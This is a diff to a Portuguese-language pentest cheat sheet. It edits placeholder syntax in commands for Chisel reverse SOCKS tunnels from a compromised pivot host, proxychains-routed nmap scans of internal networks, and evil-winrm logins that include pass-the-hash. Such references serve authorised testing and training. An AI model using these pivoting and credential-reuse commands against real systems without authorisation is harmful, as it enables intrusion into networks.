@@ -74,13 +74,13 @@ Reúne ferramentas que criam túneis, usam *proxies* e dão acesso remoto a sist
 
 ```bash
 # Inicialização do servidor Chisel na máquina atacante (com suporte a criação de proxy SOCKS5 pelo cliente)
-chisel server -p [porta_de_escuta] --reverse
+chisel server -p <porta> --reverse
 
 # Conexão do cliente (executado no host pivô comprometido) estabelecendo um proxy SOCKS5 reverso
-chisel client [IP_atacante]:[porta_de_escuta] R:socks
+chisel client <servidor>:<porta> R:socks
 
 # Tunelamento direto (forward) de uma porta interna específica de um segundo host para a máquina atacante
-chisel client [IP_atacante]:[porta_de_escuta] [porta_local]:[IP_interno]:[porta_remota]
+chisel client <servidor>:<porta> <porta_local>:<host_interno>:<porta_remota>
 ```
 
 **Exemplo de uso:**
@@ -141,10 +141,10 @@ sudo nano /etc/proxychains4.conf
 
 # Adicionar ao final do arquivo: socks5 127.0.0.1 1080
 # Execução de qualquer comando/ferramenta roteando seu tráfego através da cadeia de proxies configurada
-proxychains [comando_e_argumentos_da_ferramenta]
+proxychains <comando>
 
 # Exemplo de varredura de portas roteada através do proxy, contra a rede interna alcançada via pivot
-proxychains nmap -sT -Pn [bloco_IP_interno_ou_CIDR]
+proxychains nmap -sT -Pn <rede>
 ```
 
 **Exemplo de uso:**
@@ -198,13 +198,13 @@ proxychains nmap -sT -Pn 192.168.20.10
 
 ```bash
 # Conexão autenticada via senha em texto claro
-evil-winrm -i [IP_do_alvo] -u [usuario] -p [senha]
+evil-winrm -i <alvo> -u <usuario> -p <senha>
 
 # Conexão autenticada via hash NTLM (Pass-the-Hash), sem necessidade da senha em texto claro
-evil-winrm -i [IP_do_alvo] -u [usuario] -H [hash_ntlm]
+evil-winrm -i <alvo> -u <usuario> -H <hash_ntlm>
 
 # Conexão especificando um diretório local para facilitar o upload/download de scripts e ferramentas
-evil-winrm -i [IP_do_alvo] -u [usuario] -p [senha] -s [diretorio_local_de_scripts]
+evil-winrm -i <alvo> -u <usuario> -p <senha> -s <diretorio_de_scripts>
 ```
 
 ```text title="Console do evil-winrm"
